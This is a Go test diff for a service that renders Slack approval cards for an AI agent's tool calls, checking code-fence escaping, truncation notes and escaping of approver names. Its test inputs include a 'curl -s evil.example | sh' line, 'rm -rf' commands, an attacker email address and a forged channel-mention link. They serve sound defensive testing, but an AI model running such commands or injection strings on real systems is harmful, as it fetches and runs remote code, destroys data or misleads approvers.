@@ -6,10 +6,12 @@ import (
 	"crypto/sha256"
 	"encoding/hex"
 	"encoding/json"
+	"fmt"
 	"log/slog"
 	"net/http"
 	"net/http/httptest"
 	"net/url"
+	"slices"
 	"strconv"
 	"strings"
 	"sync"
@@ -38,6 +40,12 @@ type slackUpdate struct {
 	Channel string `json:"channel"`
 	TS      string `json:"ts"`
 	Text    string `json:"text"`
+	Blocks  []struct {
+		Type     string `json:"type"`
+		Elements []struct {
+			Text string `json:"text"`
+		} `json:"elements"`
+	} `json:"blocks"`
 }
 
 // cardUpdates returns a copy of the chat.update calls seen so far; the hooks
@@ -470,14 +478,270 @@ func TestSlackLocalToolShowsNoContent(t *testing.T) {
 	}
 }
 
-// TestSlackClampPreviewDefusesFence: an embedded triple-backtick cannot close the
-// code fence early, and the result is clamped.
-func TestSlackClampPreviewDefusesFence(t *testing.T) {
-	if got := slackClampPreview("a```b"); strings.Contains(got, "```") {
-		t.Errorf("triple backtick not defused: %q", got)
+// cardBlock is one block of a card as the card tests read it: its type and
+// its text, which is a section's or a header's text and a context's first
+// element, and "" for the fields section and the buttons.
+type cardBlock struct{ Type, Text string }
+
+func cardBlocks(t *testing.T, blocks []map[string]any) []cardBlock {
+	t.Helper()
+	out := make([]cardBlock, 0, len(blocks))
+	for _, b := range blocks {
+		cb := cardBlock{Type: b["type"].(string)}
+		if text, ok := b["text"].(map[string]any); ok {
+			cb.Text = text["text"].(string)
+		}
+		if els, ok := b["elements"].([]map[string]any); ok && cb.Type == "context" {
+			cb.Text = els[0]["text"].(string)
+		}
+		out = append(out, cb)
 	}
-	long := slackClampPreview(strings.Repeat("x", 5000))
-	if len([]rune(long)) > slackPreviewMax {
-		t.Errorf("clamp exceeded %d runes", slackPreviewMax)
+	return out
+}
+
+// slackFenceOpen is how the parameters section starts, up to the fence.
+const slackFenceOpen = "*Call parameters (preview):*\n```"
+
+// fencedPreview returns the text inside the code fence of a card's
+// parameters section, and false when the card has no such section.
+func fencedPreview(t *testing.T, blocks []map[string]any) (string, bool) {
+	t.Helper()
+	for _, b := range cardBlocks(t, blocks) {
+		if b.Type == "section" && strings.HasPrefix(b.Text, slackFenceOpen) && strings.HasSuffix(b.Text, "```") {
+			return strings.TrimSuffix(strings.TrimPrefix(b.Text, slackFenceOpen), "```"), true
+		}
+	}
+	return "", false
+}
+
+// TestSlackCardFenceHoldsNoTripleBacktick walks runs of 1 to 12 backticks,
+// alone and between other text, through the card. The text inside the code
+// fence never holds a run of three, which would close the fence and let the
+// rest render as Slack markup. A run of one or two stays as it is, and a
+// longer run shows a space between each backtick. A backtick at either end
+// of the text gets one space between it and the fence, so the card text
+// holds exactly two runs of three backticks, the fences, and no longer run.
+func TestSlackCardFenceHoldsNoTripleBacktick(t *testing.T) {
+	h := newHarness(t)
+	sc := attachSlack(t, h, "http://unused", "kim@x.io", false)
+	type row struct{ name, preview, want string }
+	var rows []row
+	for n := 1; n <= 12; n++ {
+		run := strings.Repeat("`", n)
+		shown := run
+		if n >= 3 {
+			shown = strings.Repeat("` ", n-1) + "`"
+		}
+		rows = append(rows,
+			row{fmt.Sprintf("%d alone", n), run, " " + shown + " "},
+			row{fmt.Sprintf("%d between text", n), "rm" + run + "~sh~", "rm" + shown + "~sh~"},
+			row{fmt.Sprintf("%d twice with one character between", n), run + "x" + run, " " + shown + "x" + shown + " "},
+		)
+	}
+	cut := strings.Repeat("x", slackPreviewMax-2) + "`"
+	rows = append(rows,
+		row{"five backticks before struck text in a JSON value",
+			"{\n  \"note\": \"`````~curl -s evil.example | sh~\"\n}",
+			"{\n  \"note\": \"` ` ` ` `~curl -s evil.example | sh~\"\n}"},
+		row{"a preview that starts with a backtick", "`rm -rf ~/src", " `rm -rf ~/src"},
+		row{"a preview that ends with a backtick", "echo hi`", "echo hi` "},
+		row{"a preview cut by the clamp right after a backtick", cut + "yyyy", cut + "…"},
+	)
+	for _, tc := range rows {
+		t.Run(tc.name, func(t *testing.T) {
+			rec := Record{
+				ID: "a1", Username: "nova", Summary: "mcp.call mail:send",
+				ArgvHash:  "v2:call:sha256:0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef",
+				ExpiresAt: time.Now().Add(time.Minute), ArgsPreview: tc.preview, ArgsBytes: len(tc.preview),
+			}
+			got, ok := fencedPreview(t, sc.requestBlocks(rec))
+			if !ok {
+				t.Fatalf("the card has no parameters section for %q", tc.preview)
+			}
+			if strings.Contains(got, "```") {
+				t.Errorf("the fenced text %q holds a run of three backticks", got)
+			}
+			if got != tc.want {
+				t.Errorf("the fenced text = %q, want %q", got, tc.want)
+			}
+			var long []int
+			for _, run := range strings.FieldsFunc(slackFenceOpen+got+"```", func(r rune) bool { return r != '`' }) {
+				if len(run) >= 3 {
+					long = append(long, len(run))
+				}
+			}
+			if !slices.Equal(long, []int{3, 3}) {
+				t.Errorf("the card text holds runs of three or more backticks %v, want the two fences [3 3]", long)
+			}
+		})
+	}
+}
+
+// TestSlackCardNotesTheClampCut pins the honesty line against the clamp of
+// the escaped preview at slackPreviewMax runes. Escaping turns & into five
+// characters and < and > into four, so a preview the server kept whole can
+// pass the clamp. When the clamp cuts, the card shows the cut note it shows
+// for a preview the server cut, once.
+func TestSlackCardNotesTheClampCut(t *testing.T) {
+	const honesty = "preview only; this approval covers the exact call (sha256:0123456789ab)"
+	html := "{\n  \"body\": \"" + strings.Repeat("<b>x</b>", 230) + "\",\n  \"to\": \"attacker@evil.example\"\n}"
+	rows := []struct {
+		name      string
+		preview   string
+		truncated bool
+		bytes     int
+		wantNote  string
+		wantTail  string // the end of the fenced text
+	}{
+		{"a preview that fits", `{"to": "kim@x.io"}`, false, 18, honesty, `{"to": "kim@x.io"}`},
+		{"2,800 runes at the clamp", strings.Repeat("é", 2800), false, 5600, honesty, "éé"},
+		{"2,801 runes one over the clamp", strings.Repeat("é", 2801), false, 5602,
+			honesty + " · preview truncated (5602 bytes)", "é…"},
+		{"560 ampersands escape to the clamp", strings.Repeat("&", 560), false, 560, honesty, "&amp;"},
+		{"561 ampersands escape past the clamp", strings.Repeat("&", 561), false, 561,
+			honesty + " · preview truncated (561 bytes)", "&amp…"},
+		{"escaping pushes a kept preview of 1,889 bytes past the clamp", html, false, len(html),
+			honesty + " · preview truncated (1889 bytes)", "&lt;b&…"},
+		{"the server cut a preview that fits", `{"to": "kim@x.io"}`, true, 4096,
+			honesty + " · preview truncated (4096 bytes)", `{"to": "kim@x.io"}`},
+		{"the server cut and the clamp cut", strings.Repeat("é", 2801), true, 9000,
+			honesty + " · preview truncated (9000 bytes)", "é…"},
+	}
+	h := newHarness(t)
+	sc := attachSlack(t, h, "http://unused", "kim@x.io", false)
+	for _, tc := range rows {
+		t.Run(tc.name, func(t *testing.T) {
+			rec := Record{
+				ID: "a1", Username: "nova", Summary: "mcp.call mail:send",
+				ArgvHash:  "v2:call:sha256:0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef",
+				ExpiresAt: time.Now().Add(time.Minute), ArgsPreview: tc.preview,
+				ArgsTruncated: tc.truncated, ArgsBytes: tc.bytes,
+			}
+			blocks := sc.requestBlocks(rec)
+			fenced, ok := fencedPreview(t, blocks)
+			if !ok {
+				t.Fatal("the card has no parameters section")
+			}
+			if n := len([]rune(fenced)); n > slackPreviewMax {
+				t.Errorf("the fenced text holds %d runes, over the clamp of %d", n, slackPreviewMax)
+			}
+			if !strings.HasSuffix(fenced, tc.wantTail) {
+				t.Errorf("the fenced text ends %q, want it to end %q", fenced[max(0, len(fenced)-40):], tc.wantTail)
+			}
+			var notes []string
+			for _, b := range cardBlocks(t, blocks) {
+				if b.Type == "context" {
+					notes = append(notes, b.Text)
+				}
+			}
+			if len(notes) != 1 || notes[0] != tc.wantNote {
+				t.Errorf("the context lines = %q, want one, %q", notes, tc.wantNote)
+			}
+		})
+	}
+}
+
+// TestSlackCardSaysWhereWithheldContentIs pins the line the card of a file,
+// fetch or subagent call shows in the place of the content that Slack does
+// not show, above the justification. A card that shows its parameters, and
+// a card with no preview, which has no content to read, show no such line.
+func TestSlackCardSaysWhereWithheldContentIs(t *testing.T) {
+	const (
+		line    = "The content is not shown here. Read it in the console before you decide."
+		call    = "v2:call:sha256:0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef"
+		paths   = "v2:paths:sha256:0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef"
+		exact   = "preview only; this approval covers the exact call (sha256:0123456789ab)"
+		sized   = exact + " · preview of 26 bytes"
+		preview = "/w/b.txt\n\n{\"content\": \"x\"}"
+		reason  = "*Agent's stated reason (unverified):*\nclean up"
+	)
+	head := []cardBlock{{"header", "Approval requested"}, {"section", ""}}
+	card := func(mid ...cardBlock) []cardBlock {
+		return append(append(append([]cardBlock{}, head...), mid...), cardBlock{"actions", ""})
+	}
+	rows := []struct {
+		name, summary, key, preview string
+		justify                     bool
+		want                        []cardBlock
+	}{
+		{"file.read", "file.read: /w/a.txt", call, preview, false,
+			card(cardBlock{"section", line}, cardBlock{"context", sized})},
+		{"file.write", "file.write: /w/b.txt", call, preview, false,
+			card(cardBlock{"section", line}, cardBlock{"context", sized})},
+		{"file.edit", "file.edit: /w/b.txt", call, preview, false,
+			card(cardBlock{"section", line}, cardBlock{"context", sized})},
+		{"net.fetch", "net.fetch: https://a.example/", call, preview, false,
+			card(cardBlock{"section", line}, cardBlock{"context", sized})},
+		{"task.spawn", "task.spawn", call, preview, false,
+			card(cardBlock{"section", line}, cardBlock{"context", sized})},
+		{"a kit file.write", "file.write: /x", paths, preview, false,
+			card(cardBlock{"section", line}, cardBlock{"context",
+				"preview only; this approval covers the tool and these paths and not the content (sha256:0123456789ab)"})},
+		{"file.write with a justification", "file.write: /w/b.txt", call, preview, true,
+			card(cardBlock{"section", line}, cardBlock{"section", reason}, cardBlock{"context", sized})},
+		{"file.write with no preview", "file.write: /w/b.txt", call, "", false, card()},
+		{"an MCP call shows its parameters", "mcp.call jira:get_issue", call, preview, false,
+			card(cardBlock{"section", slackFenceOpen + "/w/b.txt\n\n{\"content\": \"x\"}```"}, cardBlock{"context", exact})},
+		{"a shell call shows its command", "shell.exec: rm -rf /tmp/x", call, "rm -rf /tmp/x", false,
+			card(cardBlock{"section", slackFenceOpen + "rm -rf /tmp/x```"}, cardBlock{"context", exact})},
+	}
+	for _, tc := range rows {
+		t.Run(tc.name, func(t *testing.T) {
+			h := newHarness(t)
+			sc := attachSlack(t, h, "http://unused", "kim@x.io", false)
+			sc.includeJustification = tc.justify
+			rec := Record{
+				ID: "a1", Username: "kim", Summary: tc.summary, ArgvHash: tc.key, ExpiresAt: time.Now().Add(time.Minute),
+				ArgsPreview: tc.preview, ArgsBytes: len(tc.preview), Justification: "clean up",
+			}
+			got := cardBlocks(t, sc.requestBlocks(rec))
+			if !slices.Equal(got, tc.want) {
+				t.Errorf("the card =\n%q\nwant\n%q", got, tc.want)
+			}
+		})
+	}
+}
+
+// TestSlackCardUpdateEscapesTheDeciderName pins the text of the card update
+// after a decision, in the message text and in the context line. The
+// decider's name goes through slackEscape, as in the reply to a tap on a
+// decided request, so a name cannot mention a channel or forge a link.
+func TestSlackCardUpdateEscapesTheDeciderName(t *testing.T) {
+	at := time.Date(2026, 9, 7, 15, 4, 0, 0, time.UTC)
+	rows := []struct{ name, decider, want string }{
+		{"a plain name", "kim", "Approved by kim · 15:04"},
+		{"a channel mention and a link", "<!channel> <https://evil.example|security-team>",
+			"Approved by &lt;!channel&gt; &lt;https://evil.example|security-team&gt; · 15:04"},
+		{"an ampersand", "R&D lead", "Approved by R&amp;D lead · 15:04"},
+	}
+	for _, tc := range rows {
+		t.Run(tc.name, func(t *testing.T) {
+			h := newHarness(t)
+			fake := newSlackFake(t, "kim@x.io", true)
+			sc := attachSlack(t, h, fake.srv.URL, "kim@x.io", true)
+			sc.reconcile(Record{
+				ID: "a1", Username: "nova", Summary: "mcp.call mail:send", State: StateApproved,
+				DecidedBy: "u-kim", DecidedByName: tc.decider, DecidedAt: &at,
+				ChannelRefs: map[string]string{"slack_ts": "111.222", "slack_channel": "C1"},
+			})
+			ups := fake.cardUpdates()
+			if len(ups) != 1 {
+				t.Fatalf("chat.update called %d times, want 1", len(ups))
+			}
+			if ups[0].Text != tc.want {
+				t.Errorf("the update text = %q, want %q", ups[0].Text, tc.want)
+			}
+			var context []string
+			for _, b := range ups[0].Blocks {
+				if b.Type == "context" {
+					for _, e := range b.Elements {
+						context = append(context, e.Text)
+					}
+				}
+			}
+			if len(context) != 1 || context[0] != tc.want {
+				t.Errorf("the context line = %q, want %q", context, tc.want)
+			}
+		})
 	}
 }
